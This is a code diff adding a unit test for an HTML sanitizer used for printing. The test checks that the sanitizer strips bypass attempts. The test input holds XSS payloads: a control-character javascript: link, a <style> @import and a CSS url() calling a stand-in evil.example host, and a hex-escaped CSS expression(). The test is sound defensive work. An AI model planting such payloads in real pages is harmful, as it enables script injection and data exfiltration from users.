@@ -46,4 +46,20 @@ describe('sanitizePrintHtml', () => {
     expect(clean).not.toContain('data:text/html');
     expect(clean).toContain('فلتر زيت أصلي');
   });
+
+  it('neutralizes control-char javascript URLs, <style> tags, CSS url(), and CSS hex escapes', () => {
+    const bypassAttempt = `
+      <div>
+        <style>@import url('https://evil.example/exfil.css');</style>
+        <a href="\u0001javascript:alert(1)">خبيث</a>
+        <div style="background-image:url(https://evil.example/pixel.png);width:\\65xpression(alert(1));color:#111;">آمن</div>
+      </div>
+    `;
+    const clean = sanitizePrintHtml(bypassAttempt);
+    expect(clean).not.toMatch(/<style/i);
+    expect(clean).not.toMatch(/javascript:/i);
+    expect(clean).not.toMatch(/url\s*\(/i);
+    expect(clean).not.toMatch(/65xpression/i);
+    expect(clean).toContain('آمن');
+  });
 });
